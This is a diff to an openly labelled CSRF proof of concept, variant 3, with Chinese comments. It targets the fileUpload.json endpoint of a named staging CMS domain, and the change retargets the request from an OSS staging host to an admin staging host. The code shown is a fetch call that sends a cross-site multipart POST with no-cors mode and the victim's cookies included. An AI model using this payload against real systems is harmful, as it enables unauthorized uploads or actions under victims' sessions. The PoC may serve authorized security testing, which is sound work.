@@ -105,7 +105,7 @@ CSRF PoC (变体3) —— 针对 fileUpload.json 接口
 
         // 使用 fetch 发送跨站请求
         // 注意：multipart/form-data 不需要手动设置 Content-Type，浏览器会自动设置正确的 boundary
-        fetch("https://yidun-cms-oss-stage.nwcdcloud.cn/modules/admin/cms/fileUpload.json", {
+        fetch("https://yidun-cms-admin-stage.nwcdcloud.cn/modules/admin/cms/fileUpload.json", {
             method: "POST",
             mode: "no-cors",          // no-cors 模式允许发送简单请求（包括 multipart/form-data）
             credentials: "include",   // 携带跨站 Cookie
